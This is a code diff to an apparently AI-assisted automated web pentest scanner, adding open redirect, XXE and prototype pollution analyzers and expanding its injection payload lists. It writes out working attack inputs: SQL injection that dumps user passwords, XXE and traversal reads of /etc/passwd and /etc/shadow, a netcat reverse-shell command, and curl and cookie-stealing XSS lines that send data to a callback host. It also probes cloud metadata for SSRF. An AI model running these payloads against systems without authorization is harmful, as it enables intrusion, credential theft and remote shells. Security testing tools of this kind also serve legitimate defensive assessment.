@@ -26,6 +26,32 @@ from bedrock_client import call_haiku, call_sonnet, ReActSession
 from sandbox_exploit import run_sandbox_exploit
 from proof_agent import ProofAgent
 
+
+async def _resilient_request(client: httpx.AsyncClient, method: str, url: str,
+                              max_retries: int = 2, **kwargs) -> httpx.Response | None:
+    """HTTP request with retry on transient failures (429, 502, 503, 504)."""
+    kwargs.setdefault("timeout", 10)
+    for attempt in range(max_retries + 1):
+        try:
+            resp = await client.request(method, url, **kwargs)
+            if resp.status_code == 429 and attempt < max_retries:
+                retry_after = float(resp.headers.get("retry-after", "2"))
+                await asyncio.sleep(min(retry_after, 5))
+                continue
+            if resp.status_code in (502, 503, 504) and attempt < max_retries:
+                await asyncio.sleep(1 * (attempt + 1))
+                continue
+            return resp
+        except (httpx.ConnectError, httpx.ReadTimeout, httpx.ConnectTimeout) as e:
+            if attempt < max_retries:
+                await asyncio.sleep(1 * (attempt + 1))
+                continue
+            return None
+        except Exception:
+            return None
+    return None
+
+
 SEVERITY_WEIGHTS = {"critical": 20, "high": 10, "medium": 5, "low": 2}
 
 
@@ -420,6 +446,9 @@ async def _plan_attack_strategy(scan_id: str, attack_surface: AttackSurface, sta
         ("SSRF", _analyze_ssrf),
         ("IDOR", _analyze_idor),
         ("Architecture", _analyze_architecture),
+        ("Open Redirect", _analyze_open_redirect),
+        ("XXE", _analyze_xxe),
+        ("Prototype Pollution", _analyze_prototype_pollution),
     ]
 
     try:
@@ -442,7 +471,7 @@ async def _plan_attack_strategy(scan_id: str, attack_surface: AttackSurface, sta
             "sample_paths": [ep.get("path", "/") for ep in attack_surface.endpoints[:15]],
         }
 
-        system = """You are an attack strategist for a black-box pentest. Given the attack surface summary, decide which analyzers to run and in what priority order. Available analyzers: Injection, XSS, Auth, SSRF, IDOR, Architecture.
+        system = """You are an attack strategist for a black-box pentest. Given the attack surface summary, decide which analyzers to run and in what priority order. Available analyzers: Injection, XSS, Auth, SSRF, IDOR, Architecture, Open Redirect, XXE, Prototype Pollution.
 
 Return ONLY a JSON object:
 {"analyzers": [{"name": "AnalyzerName", "priority": 1, "reasoning": "why"}], "skipped": [{"name": "AnalyzerName", "reason": "why skip"}]}
@@ -452,6 +481,9 @@ Rules:
 - Skip SSRF if no URL-accepting params and no proxy/redirect/callback paths
 - Skip Auth if no auth flows found
 - Skip IDOR if no sequential ID patterns in paths
+- Skip XXE if no XML content types and no upload/import/parse endpoints
+- Skip Prototype Pollution if tech stack is not JavaScript/Node.js
+- Skip Open Redirect if no redirect/callback parameters found
 - Prioritize analyzers most likely to find vulns given the surface"""
 
         prompt = f"Plan attack strategy for this surface:\n{json.dumps(summary, default=str)}"
@@ -720,10 +752,17 @@ Begin your {analyzer_name} attack. What's your first move?"""
                     full_url = fuzz_path if fuzz_path.startswith("http") else f"{target_url.rstrip('/')}{fuzz_path}"
 
                     FUZZ_LISTS = {
-                        "sqli": ["' OR 1=1--", "' UNION SELECT NULL--", "1' AND '1'='1", "'; DROP TABLE--", "1 OR 1=1", "admin'--"],
-                        "xss": ["<script>alert(1)</script>", "<img src=x onerror=alert(1)>", "javascript:alert(1)", "<svg/onload=alert(1)>"],
-                        "traversal": ["../../../etc/passwd", "..\\..\\..\\windows\\system32\\config\\sam", "....//....//etc/passwd"],
-                        "cmdi": ["; ls", "| cat /etc/passwd", "$(whoami)", "`id`", "; ping -c 1 127.0.0.1"],
+                        "sqli": ["' OR 1=1--", "' UNION SELECT NULL--", "1' AND '1'='1", "'; DROP TABLE--", "1 OR 1=1", "admin'--",
+                                 "' AND 1=CONVERT(int,(SELECT TOP 1 table_name FROM information_schema.tables))--",
+                                 "' OR ''='", "1' ORDER BY 1--", "' HAVING 1=1--"],
+                        "xss": ["<script>alert(1)</script>", "<img src=x onerror=alert(1)>", "javascript:alert(1)", "<svg/onload=alert(1)>",
+                                "<details open ontoggle=alert(1)>", "'-alert(1)-'", "<img src=x onerror=alert`1`>"],
+                        "traversal": ["../../../etc/passwd", "..\\..\\..\\windows\\system32\\config\\sam", "....//....//etc/passwd",
+                                      "..%252f..%252f..%252fetc/passwd", "..%c0%af..%c0%af..%c0%afetc/passwd", "/proc/self/environ"],
+                        "cmdi": ["; ls", "| cat /etc/passwd", "$(whoami)", "`id`", "; ping -c 1 127.0.0.1",
+                                 "|| curl http://phantom.callback/$(whoami)", "&& cat /etc/shadow", "| nc -e /bin/sh 127.0.0.1 4444"],
+                        "nosql": ['{"$gt":""}', '{"$ne":""}', '{"$regex":".*"}', '{"$where":"1==1"}', 'true, $where: "1 == 1"'],
+                        "ssti": ["{{7*7}}", "${7*7}", "<%= 7*7 %>", "{{config}}", "{{self.__class__.__mro__}}"],
                     }
                     payloads = FUZZ_LISTS.get(wordlist_type, FUZZ_LISTS["sqli"])
 
@@ -1399,6 +1438,9 @@ async def _run_analyzer(name: str, fn, attack_surface, state, scan_id, target_ur
         "SSRF": ep_count * 12,
         "IDOR": ep_count * 4 + len(attack_surface.api_routes) * 2,
         "Architecture": 1,
+        "Open Redirect": ep_count * 6,
+        "XXE": ep_count * 4,
+        "Prototype Pollution": len(attack_surface.api_routes) * 5,
     }
     est_tests = max(test_estimates.get(name, ep_count), 1)
 
@@ -1529,10 +1571,30 @@ async def _analyze_injection(attack_surface: AttackSurface, state: ScanState, sc
         }, time.time() * 1000)
 
     payloads = [
+        # Classic SQL Injection
         ("' OR '1'='1", "SQL Injection"),
         ("' OR 1=1--", "SQL Injection"),
         ("1' AND '1'='1", "SQL Injection"),
         ("'; WAITFOR DELAY '0:0:3'--", "Blind SQL Injection"),
+        # UNION-based
+        ("' UNION SELECT NULL,NULL,NULL--", "UNION SQL Injection"),
+        ("' UNION SELECT 1,username,password FROM users--", "UNION SQL Injection"),
+        ("1 UNION ALL SELECT NULL,@@version--", "UNION SQL Injection"),
+        # Error-based
+        ("' AND EXTRACTVALUE(1,CONCAT(0x7e,VERSION()))--", "Error-based SQL Injection"),
+        ("' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT(VERSION(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--", "Error-based SQL Injection"),
+        # NoSQL Injection
+        ('{"$gt":""}', "NoSQL Injection"),
+        ('{"$ne":""}', "NoSQL Injection"),
+        ('{"$regex":".*"}', "NoSQL Injection"),
+        # Template Injection (SSTI)
+        ("{{7*7}}", "Template Injection"),
+        ("${7*7}", "Template Injection"),
+        ("<%= 7*7 %>", "Template Injection"),
+        ("#{7*7}", "Template Injection"),
+        # LDAP Injection
+        ("*)(objectClass=*)", "LDAP Injection"),
+        ("admin)(&)", "LDAP Injection"),
     ]
 
     sql_indicators = [
@@ -1540,6 +1602,13 @@ async def _analyze_injection(attack_surface: AttackSurface, state: ScanState, sc
         "ora-", "unclosed quotation", "unexpected end", "syntax error",
         "sql error", "database error", "sequelize", "prisma",
         "typeorm", "sqlstate", "pg_", "relation \"",
+        # NoSQL indicators
+        "mongoerror", "bson", "mongo", "cast to objectid",
+        # Template injection indicators
+        "49",  # 7*7 result
+        "jinja2", "mako", "freemarker", "velocity", "thymeleaf",
+        # LDAP indicators
+        "ldap", "invalid dn", "distinguished name",
     ]
 
     test_results = []  # Collect for Claude analysis
@@ -1819,10 +1888,28 @@ async def _analyze_injection(attack_surface: AttackSurface, state: ScanState, sc
 async def _analyze_xss(attack_surface: AttackSurface, state: ScanState, scan_id: str, target_url: str, email: str):
     """Test for XSS. Only confirm if payload appears unescaped in HTML context."""
     payloads = [
+        # Classic
         '<script>alert(1)</script>',
         '"><img src=x onerror=alert(1)>',
         '<svg/onload=alert(1)>',
         "'-alert(1)-'",
+        # Polyglot XSS
+        "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcliCk=alert() )//%%0telerik%%0calert(1)//';alert(1)//\";alert(1)//-->]<svg/onload=alert()>",
+        # Event handlers
+        '" onfocus="alert(1)" autofocus="',
+        '" onmouseover="alert(1)" style="position:fixed;width:100%;height:100%"',
+        '<details open ontoggle=alert(1)>',
+        '<body onload=alert(1)>',
+        # Filter bypass
+        '<img src=x onerror=alert`1`>',
+        '<svg><animate onbegin=alert(1) attributeName=x>',
+        '<math><mi//xlink:href="data:x,<script>alert(1)</script>">',
+        # DOM XSS probes
+        'javascript:alert(document.domain)',
+        '<img src=x onerror=fetch(`https://phantom.callback/${document.cookie}`)>',
+        # Encoded variants
+        '&#60;script&#62;alert(1)&#60;/script&#62;',
+        '%3Cscript%3Ealert(1)%3C/script%3E',
     ]
 
     test_results = []
@@ -2203,6 +2290,16 @@ async def _analyze_ssrf(attack_surface: AttackSurface, state: ScanState, scan_id
         # Redirect-based SSRF
         ("http://httpbin.org/redirect-to?url=http://169.254.169.254/latest/meta-data/",
          ["ami-id", "instance-id", "meta-data"], {}),
+        # DNS rebinding
+        ("http://7f000001.nip.io/", ["server at", "apache", "nginx"], {}),
+        # Kubernetes internal
+        ("http://kubernetes.default.svc/", ["kind", "apiVersion"], {}),
+        # Docker internal
+        ("http://172.17.0.1/", ["server at", "apache", "nginx"], {}),
+        # Alternate cloud metadata
+        ("http://169.254.169.254/latest/api/token", ["token", "ttl"], {"X-aws-ec2-metadata-token-ttl-seconds": "21600"}),
+        # SSRF via DNS resolution
+        ("http://localtest.me/", ["server at", "apache", "nginx"], {}),
     ]
 
     # Only test endpoints/params likely to accept URLs
@@ -2390,6 +2487,57 @@ async def _analyze_idor(attack_surface: AttackSurface, state: ScanState, scan_id
                 except Exception:
                     continue
 
+        # Actively probe common REST collection endpoints for data leakage
+        # This catches cases where the recon didn't find resources with IDs
+        rest_collections = set()
+        for ep in attack_surface.endpoints:
+            path = ep.get("path", "")
+            # Extract collection base: /api/Users/1 -> /api/Users
+            match = re.match(r'^(/(api|rest|v\d+)/\w+)', path)
+            if match:
+                rest_collections.add(match.group(1))
+
+        for collection in rest_collections:
+            # Try to list the entire collection (data leakage)
+            full_url = f"{target_url.rstrip('/')}{collection}"
+            await _emit_attempt(scan_id, collection, "GET", "IDOR", "Collection listing")
+            try:
+                resp = await client.get(full_url, timeout=10)
+                if resp.status_code == 200:
+                    try:
+                        data = resp.json()
+                        # If it returns a list of objects, check for sensitive data
+                        items = data if isinstance(data, list) else data.get("data", data.get("items", data.get("results", [])))
+                        if isinstance(items, list) and len(items) > 1:
+                            # Check first item for sensitive fields
+                            first = items[0] if items else {}
+                            if isinstance(first, dict):
+                                sensitive = ["email", "username", "phone", "password", "token",
+                                           "secret", "ssn", "credit", "address", "card"]
+                                found = [k for k in first.keys() if any(s in k.lower() for s in sensitive)]
+                                test_results.append({
+                                    "endpoint": collection, "method": "GET",
+                                    "payload": "Collection listing without auth",
+                                    "status": resp.status_code,
+                                    "body_snippet": resp.text[:500],
+                                    "record_count": len(items),
+                                    "sensitive_fields": found,
+                                })
+                                if found:
+                                    await state.add_vuln({
+                                        "vulnType": "IDOR — Unauthenticated Data Access",
+                                        "severity": "high",
+                                        "endpoint": collection,
+                                        "method": "GET",
+                                        "payload": f"GET {collection} — no auth required",
+                                        "proof": f"Collection exposes {len(items)} records with sensitive fields: {', '.join(found)}",
+                                        "cwe": "CWE-639",
+                                    }, email)
+                    except Exception:
+                        pass
+            except Exception:
+                continue
+
     # Claude AI analysis
     await _claude_analyze(scan_id, "IDOR", test_results, state, email)
 
@@ -2554,6 +2702,271 @@ async def _check_security_headers_deep(attack_surface: AttackSurface, state: Sca
     await _emit_agent_message(scan_id, "Header Analyzer", "Report Agent",
         f"Header analysis complete. Checked {len(check_paths)} endpoints, found {inconsistencies_found} inconsistencies.",
         "finding" if inconsistencies_found > 0 else "request")
+
+
+async def _analyze_open_redirect(attack_surface: AttackSurface, state: ScanState, scan_id: str, target_url: str, email: str):
+    """Test for open redirect vulnerabilities on redirect/callback parameters."""
+    redirect_params = ["redirect", "next", "url", "return", "returnTo", "goto", "dest",
+                       "destination", "redir", "redirect_uri", "continue", "target", "callback"]
+    test_results = []
+
+    async with httpx.AsyncClient(follow_redirects=False, timeout=12,
+                                  headers={"User-Agent": "Mozilla/5.0 Phantom/1.0"}) as client:
+        for ep in attack_surface.endpoints:
+            path = ep.get("path", "/")
+            params = ep.get("params", [])
+            full_url = f"{target_url.rstrip('/')}{path}"
+
+            # Check if any param suggests redirect
+            target_params = [p for p in params if p.lower() in redirect_params]
+            path_suggests = any(w in path.lower() for w in ["login", "auth", "redirect", "callback", "return", "logout"])
+
+            if not target_params and not path_suggests:
+                continue
+
+            test_urls = [
+                "https://evil.com",
+                "//evil.com",
+                "https://evil.com@legitimate.com",
+                "/\\evil.com",
+                "https://legitimate.com.evil.com",
+                "javascript:alert(1)",
+            ]
+
+            param_names = target_params if target_params else redirect_params[:4]
+            for param_name in param_names:
+                for evil_url in test_urls:
+                    await _emit_attempt(scan_id, path, "GET", "Open Redirect", evil_url)
+                    try:
+                        resp = await client.get(full_url, params={param_name: evil_url}, timeout=10)
+                        location = resp.headers.get("location", "")
+
+                        test_results.append({
+                            "endpoint": path, "method": "GET",
+                            "payload": f"{param_name}={evil_url}",
+                            "status": resp.status_code,
+                            "location": location,
+                            "body_snippet": resp.text[:300],
+                        })
+
+                        if resp.status_code in (301, 302, 303, 307, 308):
+                            if "evil.com" in location:
+                                await state.add_vuln({
+                                    "vulnType": "Open Redirect",
+                                    "severity": "medium",
+                                    "endpoint": path,
+                                    "method": "GET",
+                                    "payload": f"{param_name}={evil_url}",
+                                    "proof": f"Redirect to attacker-controlled URL: Location: {location} (HTTP {resp.status_code})",
+                                    "cwe": "CWE-601",
+                                }, email)
+                                break
+                    except Exception:
+                        continue
+
+    await _claude_analyze(scan_id, "Open Redirect", test_results, state, email)
+
+
+async def _analyze_xxe(attack_surface: AttackSurface, state: ScanState, scan_id: str, target_url: str, email: str):
+    """Test for XML External Entity injection on endpoints accepting XML."""
+    xxe_payloads = [
+        # Classic XXE
+        ('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',
+         ["root:x:0", "root:*:0", "daemon:"]),
+        # XXE via parameter entity
+        ('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM "file:///etc/hostname">%xxe;]><foo>test</foo>',
+         []),
+        # Blind XXE with error
+        ('<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///nonexistent">]><foo>&xxe;</foo>',
+         ["no such file", "failed to open", "i/o error", "filenotfound"]),
+        # XXE via SVG
+        ('<?xml version="1.0"?><svg xmlns="http://www.w3.org/2000/svg"><text>&xxe;</text></svg>',
+         []),
+    ]
+
+    test_results = []
+    xml_content_types = ["application/xml", "text/xml", "application/soap+xml", "application/xhtml+xml"]
+
+    async with httpx.AsyncClient(follow_redirects=True, timeout=12,
+                                  headers={"User-Agent": "Mozilla/5.0 Phantom/1.0"}) as client:
+        # Find endpoints that might accept XML
+        xml_endpoints = []
+        for ep in attack_surface.endpoints:
+            ct = ep.get("contentType", "")
+            path = ep.get("path", "")
+            if any(x in ct.lower() for x in ["xml", "soap"]):
+                xml_endpoints.append(ep)
+            elif any(w in path.lower() for w in ["xml", "soap", "feed", "rss", "upload", "import", "parse"]):
+                xml_endpoints.append(ep)
+
+        # Also test forms with file upload
+        for form in attack_surface.forms:
+            fields = form.get("fields", [])
+            has_file = any(
+                (f.get("type", "") == "file" if isinstance(f, dict) else False)
+                for f in fields
+            )
+            if has_file:
+                xml_endpoints.append({"path": form.get("action", ""), "method": "POST"})
+
+        # Test all API endpoints with XML content type
+        for ep in attack_surface.endpoints[:30]:
+            path = ep.get("path", "")
+            if re.match(r'^/(api|rest|v\d+)/', path):
+                xml_endpoints.append(ep)
+
+        tested = set()
+        for ep in xml_endpoints:
+            path = ep.get("path", "/")
+            if path in tested:
+                continue
+            tested.add(path)
+            full_url = path if path.startswith("http") else f"{target_url.rstrip('/')}{path}"
+
+            for xml_payload, indicators in xxe_payloads:
+                await _emit_attempt(scan_id, path, "POST", "XXE", xml_payload[:60])
+                try:
+                    resp = await client.post(
+                        full_url,
+                        content=xml_payload.encode(),
+                        headers={"Content-Type": "application/xml", "User-Agent": "Mozilla/5.0 Phantom/1.0"},
+                        timeout=10
+                    )
+                    body = resp.text.lower()
+
+                    test_results.append({
+                        "endpoint": path, "method": "POST",
+                        "payload": xml_payload[:200],
+                        "status": resp.status_code,
+                        "body_snippet": body[:500],
+                        "content_type": resp.headers.get("content-type", ""),
+                    })
+
+                    if indicators and any(ind in body for ind in indicators):
+                        await state.add_vuln({
+                            "vulnType": "XML External Entity (XXE)",
+                            "severity": "critical",
+                            "endpoint": path,
+                            "method": "POST",
+                            "payload": xml_payload[:300],
+                            "proof": f"XXE payload triggered file disclosure (HTTP {resp.status_code})",
+                            "cwe": "CWE-611",
+                        }, email)
+                        break
+
+                    # Check for XML parsing errors (indicates XML is processed)
+                    xml_error_indicators = ["xml parsing", "sax", "xml error", "entity", "dtd", "doctype"]
+                    if any(ind in body for ind in xml_error_indicators):
+                        test_results[-1]["xml_processed"] = True
+
+                except Exception:
+                    continue
+
+    await _claude_analyze(scan_id, "XXE", test_results, state, email)
+
+
+async def _analyze_prototype_pollution(attack_surface: AttackSurface, state: ScanState, scan_id: str, target_url: str, email: str):
+    """Test for prototype pollution in Node.js/JavaScript applications."""
+    # Only run if tech stack suggests JavaScript backend
+    tech = attack_surface.tech_stack
+    is_js_backend = any(t.lower() in str(tech).lower() for t in ["node", "express", "next", "nuxt", "koa", "fastify", "nest"])
+
+    if not is_js_backend and not any("application/json" in ep.get("contentType", "") for ep in attack_surface.endpoints[:20]):
+        return  # Skip for non-JS backends
+
+    pollution_payloads = [
+        {"__proto__": {"polluted": "true"}},
+        {"constructor": {"prototype": {"polluted": "true"}}},
+        {"__proto__": {"isAdmin": True}},
+        {"__proto__": {"status": 200}},
+        {"__proto__": {"role": "admin"}},
+    ]
+
+    test_results = []
+
+    async with httpx.AsyncClient(follow_redirects=True, timeout=12,
+                                  headers={"User-Agent": "Mozilla/5.0 Phantom/1.0"}) as client:
+        api_endpoints = [ep for ep in attack_surface.endpoints
+                        if re.match(r'^/(api|rest|v\d+)/', ep.get("path", ""))]
+
+        for ep in api_endpoints[:20]:
+            path = ep.get("path", "/")
+            full_url = f"{target_url.rstrip('/')}{path}"
+
+            for payload in pollution_payloads:
+                await _emit_attempt(scan_id, path, "POST", "Prototype Pollution", json.dumps(payload)[:60])
+                try:
+                    # Send the pollution payload
+                    resp = await client.post(full_url, json=payload, timeout=10)
+
+                    test_results.append({
+                        "endpoint": path, "method": "POST",
+                        "payload": json.dumps(payload),
+                        "status": resp.status_code,
+                        "body_snippet": resp.text[:500],
+                    })
+
+                    # Check if pollution affected the response
+                    if resp.status_code == 200:
+                        try:
+                            data = resp.json()
+                            if isinstance(data, dict) and data.get("polluted") == "true":
+                                await state.add_vuln({
+                                    "vulnType": "Prototype Pollution",
+                                    "severity": "high",
+                                    "endpoint": path,
+                                    "method": "POST",
+                                    "payload": json.dumps(payload),
+                                    "proof": f"__proto__ pollution reflected in response — polluted property appeared (HTTP {resp.status_code})",
+                                    "cwe": "CWE-1321",
+                                }, email)
+                                break
+                        except Exception:
+                            pass
+
+                    # Also check if a subsequent GET reflects pollution
+                    try:
+                        check_resp = await client.get(full_url, timeout=8)
+                        if check_resp.status_code == 200:
+                            try:
+                                check_data = check_resp.json()
+                                if isinstance(check_data, dict) and check_data.get("polluted") == "true":
+                                    await state.add_vuln({
+                                        "vulnType": "Prototype Pollution",
+                                        "severity": "high",
+                                        "endpoint": path,
+                                        "method": "POST",
+                                        "payload": json.dumps(payload),
+                                        "proof": f"Server-side prototype pollution: polluted property persists across requests",
+                                        "cwe": "CWE-1321",
+                                    }, email)
+                                    break
+                            except Exception:
+                                pass
+                    except Exception:
+                        pass
+
+                except Exception:
+                    continue
+
+        # Test merge/update endpoints specifically
+        merge_paths = [ep.get("path", "") for ep in attack_surface.endpoints
+                      if any(w in ep.get("path", "").lower() for w in ["merge", "update", "patch", "settings", "config", "preferences"])]
+        for path in merge_paths[:10]:
+            full_url = f"{target_url.rstrip('/')}{path}"
+            deep_payload = {"a": {"__proto__": {"polluted": "true"}}}
+            try:
+                resp = await client.put(full_url, json=deep_payload, timeout=10)
+                test_results.append({
+                    "endpoint": path, "method": "PUT",
+                    "payload": json.dumps(deep_payload),
+                    "status": resp.status_code,
+                    "body_snippet": resp.text[:500],
+                })
+            except Exception:
+                continue
+
+    await _claude_analyze(scan_id, "Prototype Pollution", test_results, state, email)
 
 
 SEVERITY_EMOJI = {"critical": "🔴", "high": "🟠", "medium": "🟡", "low": "🔵"}
